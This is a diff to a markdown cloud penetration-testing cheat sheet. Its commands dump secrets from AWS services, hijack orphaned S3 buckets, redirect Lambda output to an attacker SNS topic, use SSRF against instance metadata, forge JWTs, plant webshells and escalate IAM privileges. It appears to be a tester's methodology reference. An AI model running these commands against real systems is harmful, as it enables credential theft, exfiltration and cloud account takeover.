@@ -6,15 +6,20 @@
 
 **[AWS](#aws)**
 - [Credentials & Setup](#credentials--setup) — [Configure profile](#configure-profile) · [Credential precedence](#credential-precedence-highest-to-lowest) · [Temporary credentials](#temporary-credentials--all-three-required)
-- [Enumeration](#enumeration) — [Who am I?](#who-am-i) · [Find credentials on host](#find-credentials-on-a-compromised-host) · [Service sweep](#quick-service-sweep--find-whats-accessible) · [Multi-region sweep](#multi-region-sweep)
-- [S3](#s3)
+- [Enumeration](#enumeration) — [Who am I?](#who-am-i) · [Find credentials on host](#find-credentials-on-a-compromised-host) · [Service sweep](#quick-service-sweep--find-whats-accessible) · [Multi-region sweep](#multi-region-sweep) · [IAM Simulation](#iam-policy-simulation)
+- [S3](#s3) — [Presigned URLs](#s3-presigned-urls) · [Bucket Hijacking](#s3-bucket-hijacking)
 - [EC2](#ec2) — [User Data](#user-data--credential-leak) · [IMDS](#imds--instance-metadata-service) · [SSRF → IMDS](#ssrf--imds) · [Instance Profile Abuse](#instance-profile-abuse-privesc)
-- [Lambda](#lambda) — [JWT forge](#jwt-forge-after-finding-secret-in-lambda-env-vars-or-source) · [PrivEsc via PassRole](#privesc-via-lambda-passrole)
+- [Lambda](#lambda) — [CloudFox](#cloudfox--dump-all-lambda-secrets) · [Deploy Keys](#deploy-keys) · [TruffleHog](#trufflehog--scan-repo-for-secrets) · [JWT forge](#jwt-forge-after-finding-secret-in-lambda-env-vars-or-source) · [PrivEsc via PassRole](#privesc-via-lambda-passrole)
 - [SNS](#sns--simple-notification-service) · [API Gateway](#api-gateway--using-a-leaked-api-key)
 - [SQS](#sqs--simple-queue-service)
+- [SSM Parameter Store](#ssm-parameter-store)
 - [Elastic Beanstalk](#elastic-beanstalk)
 - [CloudWatch](#cloudwatch)
-- [IAM](#iam) — [Enumeration Playbook](#enumeration-playbook) · [PrivEsc table](#privilege-escalation--quick-reference) · [Policy Version Rollback](#privesc--policy-version-rollback) · [Tag+CreateAccessKey](#privesc--tag--createaccesskey) · [MFA Role](#privesc--mfa-required-role)
+- [CloudFormation](#cloudformation)
+- [RDS](#rds)
+- [ECR / ECS](#ecr--ecs)
+- [Cognito](#cognito)
+- [IAM](#iam) — [Permission Bruteforce](#permission-bruteforce) · [Enumeration Playbook](#enumeration-playbook) · [PrivEsc table](#privilege-escalation--quick-reference) · [Policy Version Rollback](#privesc--policy-version-rollback) · [Tag+CreateAccessKey](#privesc--tag--createaccesskey) · [MFA Role](#privesc--mfa-required-role)
 - [Secrets Manager](#secrets-manager)
 - [STS](#sts--temporary-credentials)
 - [DynamoDB](#dynamodb)
@@ -22,18 +27,22 @@
 
 **[Azure](#azure)**
 - [AWS → Azure Mapping](#aws--azure-mapping)
+- [CLI vs PowerShell — Quick Reference](#cli-vs-powershell--quick-reference)
 - [Credentials & Setup](#credentials--setup-1) — [Login](#login) · [ROPC token](#get-graph-api-token-via-ropc-when-az-cli-session-wont-switch-accounts) · [Token scopes](#check-token-scopes-what-the-account-can-do) · [Credential precedence](#credential-precedence)
 - [Enumeration](#enumeration-2)
 - [SIEM Evasion](#siem-evasion--low-noise-enumeration)
-- [Azure AD (Entra ID)](#azure-ad-entra-id)
+- [Azure AD (Entra ID)](#azure-ad-entra-id) — [ROADrecon](#roadrecon)
 - [RBAC](#rbac)
-- [Azure Blob Storage](#azure-blob-storage)
+- [Service Principal Abuse](#service-principal-abuse) — [Add Secret (AZOwner/AZAppAdmin)](#add-secret-to-sp-azownerazappadmin) · [Login as SP](#login-as-service-principal)
+- [Authentication Administrator Abuse](#authentication-administrator-abuse)
+- [Azure Blob Storage](#azure-blob-storage) — [Key-based access](#storage-account-key-based-access)
 - [Key Vault](#key-vault)
-- [App Service](#app-service) — [Path Traversal](#path-traversal--file-inclusion) · [Kudu SCM](#kudu-scm-endpoint)
-- [Managed Identity + IMDS](#managed-identity--imds) — [App Service IDENTITY_ENDPOINT](#app-service-kudu--identity_endpoint-approach) · [VM IMDS](#vm--general-azure-resource--imds-approach) · [AzureHound](#azurehound-with-managed-identity-token)
+- [App Service](#app-service) — [Path Traversal](#path-traversal--file-inclusion) · [Kudu SCM](#kudu-scm-endpoint) · [Deployment Creds](#deployment-credentials)
+- [Managed Identity + IMDS](#managed-identity--imds)
+- [Automation Account](#automation-account) — [Enumeration](#automation-account-enumeration) · [Runbook Abuse](#runbook-abuse-privesc) · [Variable Secrets](#automation-variables)
+- [VM Run Command](#vm-run-command)
 - [Azure AD Roles — What's Dangerous](#azure-ad-roles--whats-dangerous-whats-not)
 - [BloodHound (Azure AD)](#bloodhound-azure-ad)
-- [Azure Blob Storage — Pentest Methodology](#azure-blob-storage--pentest-methodology)
 - [Azure Table Storage](#azure-table-storage)
 - [Azure Function App](#azure-function-app) — [SQL Injection](#sql-injection--testing-methodology) · [Time-based blind SQLi](#time-based-blind-sqli--data-exfiltration-mssql)
 
@@ -42,6 +51,11 @@
 - [Kubernetes — Enumeration](#kubernetes--enumeration)
 - [Kubernetes — RBAC Enumeration](#kubernetes--rbac-enumeration)
 - [Kubernetes — CronJobs](#kubernetes--cronjobs)
+- [Privileged Pod Escape](#privileged-pod-escape)
+- [Kubelet API (port 10250)](#kubelet-api-port-10250)
+- [hostPID / hostNetwork Abuse](#hostpid--hostnetwork-abuse)
+- [etcd — Direct Access](#etcd--direct-access)
+- [Helm — Secret Extraction](#helm--secret-extraction)
 - [EKS — IMDS from Inside a Pod](#eks--imds-from-inside-a-pod)
 - [EKS — SSM Session on EC2 Node](#eks--ssm-session-on-ec2-node)
 - [EKS — containerd: Exec into Any Container](#eks--containerd-exec-into-any-container-on-the-node)
@@ -72,7 +86,7 @@ aws configure --profile <name>
 2. `--profile` flag
 3. Default profile in `~/.aws/credentials`
 
-> Env vars override `--profile` entirely. Always `unset` before switching back to a profile.
+> Env vars always win — they override `--profile`. If you're getting unexpected identity, `unset` first.
 
 ```bash
 unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
@@ -93,18 +107,18 @@ export AWS_SESSION_TOKEN=<token>
 ```bash
 aws sts get-caller-identity --profile <profile>
 ```
-> Always run first. Returns Account ID, User ARN, UserID. Username is needed for all subsequent IAM commands.
+> Run this first, every time. If it shows unexpected identity — you exported old creds and forgot to unset.
 
 ### Find credentials on a compromised host
 ```bash
 cat ~/.aws/credentials
 cat ~/.aws/config
 env | grep -iE 'aws|key|secret|token'
+find / -name "*.pem" -o -name "credentials" 2>/dev/null | grep -v proc
 ```
 
 ### Find region
 ```bash
-# From config file
 cat ~/.aws/config
 
 # From IMDS (inside EC2)
@@ -119,9 +133,12 @@ aws lambda list-functions --region us-east-1 --profile <profile>
 aws sqs list-queues --region us-east-1 --profile <profile>
 aws sns list-topics --region us-east-1 --profile <profile>
 aws secretsmanager list-secrets --region us-east-1 --profile <profile>
+aws ssm describe-parameters --region us-east-1 --profile <profile>
 aws elasticbeanstalk describe-applications --profile <profile>
+aws rds describe-db-instances --region us-east-1 --profile <profile>
+aws ecr describe-repositories --region us-east-1 --profile <profile>
 ```
-> 403 = wrong/missing credentials. AccessDenied = wrong permissions. Empty response = service exists but nothing there.
+> `AccessDenied` is still useful info — it means the service exists. Empty response = nothing there or wrong region.
 
 ### Multi-region sweep
 ```bash
@@ -130,13 +147,32 @@ for r in us-east-1 us-west-2 eu-west-1 ap-southeast-1; do
   aws secretsmanager list-secrets --region $r --profile <profile> 2>/dev/null
 done
 ```
-> Secrets Manager, Lambda, EC2 are regional. If nothing in us-east-1, try other regions.
+> Don't assume us-east-1 — Secrets Manager, Lambda, EC2 are regional. Orgs spread stuff across regions all the time.
+
+### IAM Policy Simulation
+Simulate what actions a principal can actually perform — without running the real calls.
+
+```bash
+# Test specific actions
+aws iam simulate-principal-policy \
+  --policy-source-arn arn:aws:iam::<account>:user/<user> \
+  --action-names s3:GetObject secretsmanager:GetSecretValue iam:CreateAccessKey \
+  --profile <profile>
+
+# Test against specific resource
+aws iam simulate-principal-policy \
+  --policy-source-arn arn:aws:iam::<account>:user/<user> \
+  --action-names s3:GetObject \
+  --resource-arns arn:aws:s3:::<bucket>/* \
+  --profile <profile>
+```
+> `"EvalDecision": "allowed"` = permission granted. Useful when you have `iam:SimulatePrincipalPolicy` but don't want to trigger alarms by actually calling the service.
 
 ---
 
 ## S3
 
-Object storage. Buckets can be misconfigured to allow public read/write. Bucket names are often hardcoded in site HTML/JS source.
+Check source code / JS files for bucket names first — they leak constantly. Public misconfigs are rarer now but overprivileged IAM keys hitting private buckets is still very common.
 
 ```bash
 # List all buckets (authenticated)
@@ -153,9 +189,89 @@ aws s3 ls s3://<bucket> --no-sign-request
 
 # Upload file
 aws s3 cp <file> s3://<bucket>/<path> --profile <profile>
+
+# Check bucket ACL
+aws s3api get-bucket-acl --bucket <bucket> --profile <profile>
+
+# Check bucket policy
+aws s3api get-bucket-policy --bucket <bucket> --profile <profile>
 ```
 
 > `--no-sign-request` = unauthenticated request. Works only on public buckets. If app syncs S3 to web server — upload webshell, try `.php5` / `.phtml` if `.php` is blocked.
+
+### S3 Presigned URLs
+Time-limited URLs that grant temporary access without credentials.
+
+```bash
+# Generate presigned URL (default 1 hour)
+aws s3 presign s3://<bucket>/<key> --profile <profile>
+
+# Custom expiry (seconds)
+aws s3 presign s3://<bucket>/<key> --expires-in 3600 --profile <profile>
+
+# Check if object is accessible via presigned URL (no auth needed on the curl)
+curl "<presigned-url>"
+```
+> If you find a presigned URL in source code / logs — check if it's still valid. Presigned URLs inherit the generating principal's permissions at generation time.
+
+### S3 Bucket Hijacking
+
+Script or code references a bucket that no longer exists. You register that name in your own account → receive all uploads.
+
+```
+Victim EC2 → aws s3 cp backup.zip s3://deleted-bucket/ → NoSuchBucket
+                                                                ↓
+                                               You create "deleted-bucket" in YOUR account
+                                                                ↓
+                                               Next upload → lands in your bucket
+```
+
+```bash
+# find orphaned bucket references in EC2 User Data
+aws ec2 describe-instance-attribute \
+  --instance-id <id> --attribute userData \
+  --profile <profile> --region <region> \
+  --query 'UserData.Value' --output text | base64 -d | grep -i "s3://"
+
+# verify bucket doesn't exist (NoSuchBucket = available to hijack)
+aws s3 ls s3://<bucket-name> --profile <profile> 2>&1 | grep -i "nosuchbucket\|does not exist"
+
+# create in attacker account — us-east-1 (no LocationConstraint)
+aws s3api create-bucket --bucket <bucket-name> --profile <attacker-profile>
+
+# any other region — LocationConstraint required
+aws s3api create-bucket \
+  --bucket <bucket-name> \
+  --region us-west-2 \
+  --create-bucket-configuration LocationConstraint=us-west-2 \
+  --profile <attacker-profile>
+
+# allow cross-account uploads (if victim EC2 is in a different account)
+cat > /tmp/bucket-policy.json << 'EOF'
+{
+  "Version": "2012-10-17",
+  "Statement": [{
+    "Effect": "Allow",
+    "Principal": "*",
+    "Action": ["s3:PutObject", "s3:GetObject"],
+    "Resource": "arn:aws:s3:::<bucket-name>/*"
+  }]
+}
+EOF
+aws s3api put-bucket-policy \
+  --bucket <bucket-name> \
+  --policy file:///tmp/bucket-policy.json \
+  --profile <attacker-profile>
+
+# watch for incoming files
+watch -n 10 "aws s3 ls s3://<bucket-name> --profile <attacker-profile>"
+
+# download everything
+aws s3 sync s3://<bucket-name> ./loot --profile <attacker-profile>
+```
+
+> Uploaded files are usually deployment packages or backups — source code, .env files, DB passwords, SSH keys.
+> Also check Lambda env vars and Elastic Beanstalk config for bucket references, not just User Data.
 
 ---
 
@@ -168,6 +284,9 @@ aws ec2 describe-instances --region us-east-1 --profile <profile>
 
 # Check instance profile (IAM role attached to EC2)
 aws ec2 describe-iam-instance-profile-associations --region us-east-1 --profile <profile>
+
+# Security groups — find open ports
+aws ec2 describe-security-groups --region us-east-1 --profile <profile>
 ```
 
 ### User Data — credential leak
@@ -210,7 +329,6 @@ http://<target>/?url=http://169.254.169.254/latest/meta-data/iam/security-creden
 ```
 
 **Vector 2 — Misconfigured reverse proxy:**
-If nginx/HAProxy forwards requests without restricting internal IPs:
 ```bash
 # Via Host header
 curl http://<proxy-ip>/latest/meta-data/iam/security-credentials/ \
@@ -275,14 +393,80 @@ aws lambda get-function-configuration --function-name <name> --region us-east-1 
 
 ### Download and inspect function source
 ```bash
-# get-function returns Code.Location — download the zip
 url=$(aws lambda get-function --function-name <name> --region us-east-1 --profile <profile> | python3 -c "import sys,json; print(json.load(sys.stdin)['Code']['Location'])")
 wget "$url" -O /tmp/lambda.zip
 cd /tmp && unzip lambda.zip
 ```
 
+### CloudFox — dump all Lambda secrets
+
+CloudFox automates extraction of secrets across all Lambda functions at once.
+
+```bash
+# install
+go install github.com/BishopFox/cloudfox@latest
+
+# dump all Lambda env vars across all functions
+cloudfox aws --profile <profile> env-vars -v2
+
+# full recon (all services)
+cloudfox aws --profile <profile> all-checks -v2
+```
+
+### Deploy Keys
+
+If Lambda env vars (or anywhere else) contain an SSH private key — it's probably a deploy key for a git repo.
+
+```bash
+# save the key and fix permissions
+echo "<key-content>" > /tmp/deploy_key
+chmod 600 /tmp/deploy_key
+
+# check which platform it works on
+for host in github.com gitlab.com bitbucket.org; do
+    result=$(ssh -i /tmp/deploy_key \
+        -o StrictHostKeyChecking=no \
+        -o BatchMode=yes \
+        -o ConnectTimeout=5 \
+        git@$host 2>&1)
+    echo "[$host] $result"
+done
+# GitHub: "Hi <org>! You've successfully authenticated" — tells you exactly which account
+# GitLab: "Welcome to GitLab, @<username>!"
+
+# clone the repo
+GIT_SSH_COMMAND="ssh -i /tmp/deploy_key -o StrictHostKeyChecking=no" \
+  git clone git@github.com:<org>/<repo>.git
+```
+
+### TruffleHog — scan repo for secrets
+
+Checks every commit diff — secrets deleted in later commits still exist in old ones.
+
+```bash
+# install
+pip install trufflehog
+
+# scan cloned local repo (run from inside repo dir)
+trufflehog git file:///$PWD
+
+# only verified secrets (calls APIs to confirm keys are still active)
+trufflehog git file:///$PWD --only-verified
+
+# scan remote repo without cloning
+trufflehog github --repo https://github.com/<org>/<repo>
+
+# scan private repo via deploy key
+GIT_SSH_COMMAND="ssh -i /tmp/deploy_key -o StrictHostKeyChecking=no" \
+  trufflehog git file:///$PWD
+
+# json output
+trufflehog git file:///$PWD --json | jq .
+```
+
+> Always scan git history even if current code looks clean — secrets live in old commits forever.
+
 ### JWT forge (after finding secret in Lambda env vars or source)
-If app uses JWT for auth and you found the signing secret:
 ```bash
 python3 -c "import jwt; print(jwt.encode({'username': 'admin', 'role': 'admin'}, '<secret>', algorithm='HS256'))"
 ```
@@ -337,18 +521,45 @@ aws lambda update-function-code \
 Pub/sub messaging. Topic = channel, Publisher = sender, Subscriber = receiver. If `sns:Subscribe` is open — anyone can subscribe and receive all messages, including leaked credentials.
 
 ```bash
-# List topics
+# List topics (check all regions — SNS is regional)
 aws sns list-topics --region us-east-1 --profile <profile>
+aws sns list-topics --region us-west-2 --profile <profile>
 
-# Subscribe via email — messages delivered to inbox
+# Subscribe attacker email to existing topic
 aws sns subscribe \
   --topic-arn <arn> \
   --protocol email \
   --notification-endpoint <your@email.com> \
-  --region us-east-1 \
+  --region us-west-2 \
   --profile <profile>
 ```
+
 > AWS sends a confirmation email — must click to activate before messages are delivered.
+> `sns:Subscribe` on an existing topic = insert yourself into a legitimate data pipeline without touching RDS or S3 directly.
+
+### SNS — Lambda code modification for full data exfiltration
+
+```bash
+# 1. Download Lambda source
+url=$(aws lambda get-function --function-name <name> --region us-west-2 --profile <profile> \
+  | python3 -c "import sys,json; print(json.load(sys.stdin)['Code']['Location'])")
+wget "$url" -O /tmp/lambda.zip
+cd /tmp && unzip lambda.zip
+
+# 2. Modify code — replace S3 upload with SNS publish to attacker topic
+# 3. Repackage
+zip -r /tmp/rds-to-s3-export.zip *
+
+# 4. Deploy modified code
+aws lambda update-function-code \
+  --function-name <name> \
+  --zip-file fileb:///tmp/rds-to-s3-export.zip \
+  --region us-west-2 \
+  --profile <profile>
+
+# 5. Invoke immediately
+aws lambda invoke --function-name <name> --region us-west-2 --profile <profile> /tmp/out.json
+```
 
 ### API Gateway — using a leaked API key
 ```bash
@@ -370,7 +581,7 @@ curl -H "x-api-key: <key>" \
 
 ## SQS — Simple Queue Service
 
-Message queue. Producer sends, consumer (often Lambda) processes asynchronously. Web app validates before sending to queue — but if you have `sqs:SendMessage` directly, you bypass all validation.
+Message queue. Producer sends, consumer (often Lambda) processes asynchronously.
 
 ```bash
 # List queues
@@ -392,13 +603,48 @@ aws sqs send-message \
   --region us-east-1
 ```
 
-> Message format comes from web app or Lambda source code — find exposed source, read how it builds the message body, forge it with modified values.
+---
+
+## SSM Parameter Store
+
+Underrated target. Devs store creds here thinking it's "safer than env vars." Two types: `String` (plaintext) and `SecureString` (KMS-encrypted — needs `kms:Decrypt`).
+
+```bash
+# List all parameters
+aws ssm describe-parameters --region us-east-1 --profile <profile>
+
+# Read all parameters recursively (with decryption)
+aws ssm get-parameters-by-path \
+  --path / \
+  --recursive \
+  --with-decryption \
+  --region us-east-1 \
+  --profile <profile>
+
+# Read specific parameter
+aws ssm get-parameter \
+  --name <name> \
+  --with-decryption \
+  --region us-east-1 \
+  --profile <profile>
+
+# Search by prefix
+aws ssm get-parameters-by-path \
+  --path /prod/ \
+  --recursive \
+  --with-decryption \
+  --region us-east-1 \
+  --profile <profile>
+```
+
+> `--with-decryption` requires `kms:Decrypt` on the key used. Without it — SecureString values show as encrypted text.
+> Common paths: `/prod/`, `/app/`, `/rds/`, `/database/`, `/secrets/`.
 
 ---
 
 ## Elastic Beanstalk
 
-PaaS — AWS manages EC2/load balancer/autoscaling. Environment variables are stored in config and commonly contain hardcoded credentials.
+PaaS — AWS manages EC2/load balancer/autoscaling. Environment variables commonly contain hardcoded credentials.
 
 ```bash
 # List applications
@@ -413,7 +659,7 @@ aws elasticbeanstalk describe-configuration-settings \
   --environment-name <env> \
   --profile <profile>
 ```
-> Look for `EnvironmentVariables` under `aws:cloudformation:template:parameter` namespace. Common keys: `SECRET_KEY`, `ACCESS_KEY`, `API_KEY`, `PASSWORD`, `DB_PASSWORD`.
+> Look for `EnvironmentVariables` under `aws:cloudformation:template:parameter` namespace.
 
 **Attack chain:**
 ```
@@ -449,30 +695,182 @@ aws logs get-log-events \
 
 ---
 
+## CloudFormation
+
+Infrastructure as code. Templates often contain hardcoded credentials, resource configs, and secrets.
+
+```bash
+# List stacks
+aws cloudformation list-stacks --region us-east-1 --profile <profile>
+
+# Get stack template (may contain creds, keys, configs)
+aws cloudformation get-template \
+  --stack-name <stack> \
+  --region us-east-1 \
+  --profile <profile>
+
+# Get stack parameters and outputs (outputs often contain endpoints, keys)
+aws cloudformation describe-stacks \
+  --stack-name <stack> \
+  --region us-east-1 \
+  --profile <profile>
+
+# List all stack resources
+aws cloudformation list-stack-resources \
+  --stack-name <stack> \
+  --region us-east-1 \
+  --profile <profile>
+```
+
+> `Outputs` section often exposes: S3 bucket names, RDS endpoints, API URLs, access keys.
+> Templates may have `NoEcho: false` on sensitive parameters — meaning the value is visible in describe-stacks output.
+
+---
+
+## RDS
+
+Managed relational databases. Often protected by VPC — but access from a compromised EC2/Lambda inside the same VPC bypasses network restrictions.
+
+```bash
+# List DB instances
+aws rds describe-db-instances --region us-east-1 --profile <profile>
+
+# List DB clusters (Aurora)
+aws rds describe-db-clusters --region us-east-1 --profile <profile>
+
+# Get connection string format from output:
+# Endpoint.Address + Port + DBName + MasterUsername
+
+# From inside VPC — connect directly
+mysql -h <endpoint> -u <user> -p<pass> <dbname>
+psql -h <endpoint> -U <user> -d <dbname>
+
+# Check if RDS has IAM auth enabled (no password needed with IAM token)
+aws rds describe-db-instances \
+  --query 'DBInstances[*].[DBInstanceIdentifier,IAMDatabaseAuthenticationEnabled]' \
+  --output table --profile <profile>
+
+# Generate IAM auth token (valid 15 min)
+aws rds generate-db-auth-token \
+  --hostname <endpoint> \
+  --port 5432 \
+  --username <db-user> \
+  --region us-east-1 \
+  --profile <profile>
+```
+
+> Credentials for RDS most likely in: Secrets Manager, SSM Parameter Store, Elastic Beanstalk env vars, Lambda env vars, EC2 User Data.
+
+---
+
+## ECR / ECS
+
+ECR = container image registry. ECS = container orchestration. Images often contain hardcoded secrets baked into layers.
+
+```bash
+# List ECR repositories
+aws ecr describe-repositories --region us-east-1 --profile <profile>
+
+# List images in repo
+aws ecr list-images --repository-name <repo> --region us-east-1 --profile <profile>
+
+# Get login credentials for Docker
+aws ecr get-login-password --region us-east-1 --profile <profile> \
+  | docker login --username AWS --password-stdin <account>.dkr.ecr.us-east-1.amazonaws.com
+
+# Pull image and inspect layers for secrets
+docker pull <account>.dkr.ecr.us-east-1.amazonaws.com/<repo>:<tag>
+docker history <image>
+docker run --rm -it <image> env
+docker run --rm -it <image> cat /app/.env
+
+# List ECS clusters
+aws ecs list-clusters --region us-east-1 --profile <profile>
+
+# List running tasks
+aws ecs list-tasks --cluster <cluster> --region us-east-1 --profile <profile>
+
+# Get task definition (contains env vars for containers)
+aws ecs describe-task-definition --task-definition <family:revision> --region us-east-1 --profile <profile>
+```
+
+> Task definitions contain `environment` arrays — often with plaintext credentials.
+
+---
+
+## Cognito
+
+User pool = authentication for web/mobile apps. Identity pool = maps authenticated users to IAM roles.
+
+```bash
+# List user pools
+aws cognito-idp list-user-pools --max-results 20 --region us-east-1 --profile <profile>
+
+# List users in pool
+aws cognito-idp list-users --user-pool-id <id> --region us-east-1 --profile <profile>
+
+# List identity pools
+aws cognito-identity list-identity-pools --max-results 20 --region us-east-1 --profile <profile>
+
+# Get identity pool roles (check for overprivileged unauthenticated role)
+aws cognito-identity get-identity-pool-roles \
+  --identity-pool-id <id> \
+  --region us-east-1 \
+  --profile <profile>
+
+# Get credentials via unauthenticated identity (if pool allows it)
+IDENTITY_ID=$(aws cognito-identity get-id \
+  --identity-pool-id <pool-id> \
+  --region us-east-1 \
+  | python3 -c "import sys,json; print(json.load(sys.stdin)['IdentityId'])")
+
+aws cognito-identity get-credentials-for-identity \
+  --identity-id $IDENTITY_ID \
+  --region us-east-1
+```
+
+> If `AllowUnauthenticatedIdentities: true` — you can get AWS credentials without logging in. Check what IAM role the unauthenticated identity maps to.
+
+---
+
 ## IAM
 
-Controls every API call in AWS. Misconfigured IAM is the #1 attack vector.
+Everything in AWS goes through IAM. Misconfigured IAM = the engagement is basically over.
 
-**Key principle:** Everything is denied by default. Explicit `Allow` required. Explicit `Deny` always wins.
+Default = deny. Explicit Allow needed. Explicit Deny always wins — even if you have Allow.
 
-### Primitives
+Two types of policies to check:
+- **Managed** — has ARN, versioned, attached to many principals. Check all versions.
+- **Inline** — embedded directly in user/role. Won't show up in managed policy lists — easy to miss.
 
-| Primitive | Description |
-|---|---|
-| User | Human identity with permanent Access Key + Secret Key |
-| Role | Temporary identity assumed by EC2, Lambda, or humans |
-| Group | Collection of users for easier policy management |
-| Policy | JSON: Effect + Action + Resource |
-| Permission Boundary | Hard ceiling — overrides any Allow |
-
-**Policy types:**
-- **Managed** — standalone, attachable to many. Has ARN and versions.
-- **Inline** — embedded in user/role. Does not appear in managed policy lists.
-
-### Attacker mindset
 ```
 Who am I? → What can I do? → Can I become someone with more permissions?
 ```
+
+### Permission Bruteforce
+
+When you have keys but can't read IAM policies — brute force what's allowed by trying every API call.
+
+```bash
+# install
+pip install enumerate-iam
+# or from source
+git clone https://github.com/andresriancho/enumerate-iam && cd enumerate-iam && pip install -r requirements.txt
+
+# run — pull keys directly from profile
+python3 enumerate-iam.py \
+  --access-key $(aws configure get aws_access_key_id --profile <profile>) \
+  --secret-key $(aws configure get aws_secret_access_key --profile <profile>) \
+  --region us-east-1 \
+  2>/dev/null | grep -v "-- skip"
+
+# filter for interesting services
+python3 enumerate-iam.py \
+  --access-key <key> --secret-key <secret> --region us-east-1 \
+  2>/dev/null | grep -v "-- skip" | grep -iE "lambda|s3|ec2|iam|secret|ssm|rds"
+```
+
+> Takes a few minutes — tries hundreds of API calls. Anything not returning AccessDenied = you have that permission.
 
 ### Enumeration Playbook
 
@@ -521,16 +919,17 @@ IAM metadata fields are rarely audited — check all of these:
 
 ### Privilege Escalation — quick reference
 
-| Permission                                                         | Path                                                          |
-| ------------------------------------------------------------------ | ------------------------------------------------------------- |
-| `iam:AttachUserPolicy`                                             | Attach `AdministratorAccess` to yourself                      |
-| `iam:CreatePolicyVersion`                                          | Create new policy version with `Action: *`                    |
-| `iam:SetDefaultPolicyVersion`                                      | Roll back to old version with broader permissions             |
-| `iam:CreateAccessKey`                                              | Create keys for another user                                  |
-| `iam:UpdateLoginProfile`                                           | Set console password for another user                         |
-| `iam:TagUser` + `iam:CreateAccessKey` (tag-conditioned)            | Tag target to satisfy condition, then create keys             |
+| Permission | Path |
+|---|---|
+| `iam:AttachUserPolicy` | Attach `AdministratorAccess` to yourself |
+| `iam:CreatePolicyVersion` | Create new policy version with `Action: *` |
+| `iam:SetDefaultPolicyVersion` | Roll back to old version with broader permissions |
+| `iam:CreateAccessKey` | Create keys for another user |
+| `iam:UpdateLoginProfile` | Set console password for another user |
+| `iam:TagUser` + `iam:CreateAccessKey` (tag-conditioned) | Tag target to satisfy condition, then create keys |
 | `iam:PassRole` + `lambda:CreateFunction` + `lambda:InvokeFunction` | Create Lambda with admin role, invoke to execute as that role |
-| `iam:PassRole` + `ec2:RunInstances`                                | Launch EC2 with admin role, read IMDS credentials             |
+| `iam:PassRole` + `ec2:RunInstances` | Launch EC2 with admin role, read IMDS credentials |
+| `ssm:StartSession` + EC2 w/ SSM agent | Shell on EC2 without SSH |
 
 ### Privesc — Policy Version Rollback
 Managed policies store up to 5 versions. Old versions are never auto-deleted.
@@ -598,16 +997,13 @@ aws sts assume-role --role-arn <arn> --role-session-name pentest
 
 ## Secrets Manager
 
-Primary target after gaining elevated access. Stores DB passwords, API keys, tokens.
+First thing to dump after getting elevated creds. DB passwords, API keys, tokens — all here. Try multiple regions.
 
 ```bash
-# List secrets (try multiple regions)
 aws secretsmanager list-secrets --region us-east-1 --profile <profile>
-
-# Read secret value
 aws secretsmanager get-secret-value --secret-id <name-or-arn> --region <region> --profile <profile>
 ```
-> `list-secrets` returns metadata only — always follow with `get-secret-value`.
+> `list-secrets` is just metadata — always follow with `get-secret-value` to get the actual value.
 
 ---
 
@@ -653,10 +1049,35 @@ aws dynamodb put-item \
   --region us-east-1 --profile <profile>
 ```
 
-> If a service reads `data` from DynamoDB and passes it to a PDF renderer (wkhtmltopdf, pd4ml) — inject `<iframe src="file:///etc/passwd">` or `<iframe src="file:///root/.aws/credentials">` to read local files as the renderer's user.
+> If a service reads `data` from DynamoDB and passes it to a PDF renderer (wkhtmltopdf, pd4ml) — inject `<iframe src="file:///etc/passwd">` or `<iframe src="file:///root/.aws/credentials">`.
 
-**SSTI/XSS via DynamoDB:**
-If app renders DynamoDB values in HTML without sanitization — inject `<script>` tags or template payloads depending on the framework.
+---
+
+## IAM Role Chaining
+
+When a role has `sts:AssumeRole` on another role — chain assumptions to escalate privileges.
+
+### Detect
+```bash
+aws iam list-attached-role-policies --role-name <role> --profile <profile>
+aws iam get-policy-version --policy-arn <arn> --version-id <v> --profile <profile>
+# Look for: "Action": "sts:AssumeRole", "Resource": "arn:aws:iam::<account>:role/<target>"
+```
+
+### Assume the next role
+```bash
+aws sts assume-role \
+  --role-arn <target-role-arn> \
+  --role-session-name pentest \
+  --profile <current-profile>
+
+export AWS_ACCESS_KEY_ID=<key>
+export AWS_SECRET_ACCESS_KEY=<secret>
+export AWS_SESSION_TOKEN=<token>
+aws sts get-caller-identity
+```
+
+> Pattern: RoleA (IRSA) → `sts:AssumeRole` → RoleB (elevated) → DynamoDB/S3/Secrets Manager
 
 ---
 
@@ -671,29 +1092,61 @@ If app renders DynamoDB values in HTML without sanitization — inject `<script>
 | EC2 | Virtual Machine / App Service |
 | S3 | Blob Storage |
 | Secrets Manager | Key Vault |
+| SSM Parameter Store | App Configuration / Key Vault |
 | VPC | VNet + NSG |
 | Instance Metadata (169.254.169.254) | Instance Metadata (169.254.169.254) — same IP, different API |
 | STS AssumeRole | Managed Identity token request |
 | CloudTrail | Azure Monitor / Activity Log |
+| IAM Role on EC2 | Managed Identity on VM/App Service |
+| Lambda | Azure Function App |
+| Organizations | Management Groups |
+
+---
+
+## CLI vs PowerShell — Quick Reference
+
+CLI and PowerShell don't always give the same results. PowerShell often shows more details or gives access to things CLI just doesn't expose.
+
+| What                 | CLI (bash)                             | PowerShell                                     |
+| -------------------- | -------------------------------------- | ---------------------------------------------- |
+| Login                | `az login`                             | `Connect-AzAccount`                            |
+| List resources       | `az resource list`                     | `Get-AzResource`                               |
+| Role assignments     | `az role assignment list`              | `Get-AzRoleAssignment`                         |
+| List users           | `az ad user list`                      | `Get-AzADUser`                                 |
+| List groups          | `az ad group list`                     | `Get-AzADGroup`                                |
+| Group members        | `az ad group member list --group <id>` | `Get-AzADGroupMember -GroupObjectId <id>`      |
+| Add to group         | no native way                          | `Add-AzADGroupMember`                          |
+| List SPs             | `az ad sp list --all`                  | `Get-AzADServicePrincipal`                     |
+| List App Regs        | `az ad app list --all`                 | `Get-AzADApplication`                          |
+| App owners           | painful                                | `Get-AzADApplicationOwner -ApplicationId <id>` |
+| Add secret to SP     | `az ad app credential reset`           | `New-AzADAppCredential`                        |
+| Key Vault secrets    | `az keyvault secret list`              | `Get-AzKeyVaultSecret`                         |
+| Storage containers   | `az storage container list`            | `Get-AzStorageContainer`                       |
+| Automation runbooks  | `az automation runbook list`           | `Get-AzAutomationRunbook`                      |
+| Automation variables | limited                                | `Get-AzAutomationVariable`                     |
+| VM run command       | `az vm run-command invoke`             | `Invoke-AzVMRunCommand`                        |
+
+> **Rule:** if CLI gives `Forbidden` or returns nothing useful — switch to PowerShell. Especially for group membership, App Registration owners, and Automation Account stuff.
 
 ---
 
 ## Credentials & Setup
-
-### Install az cli
-```bash
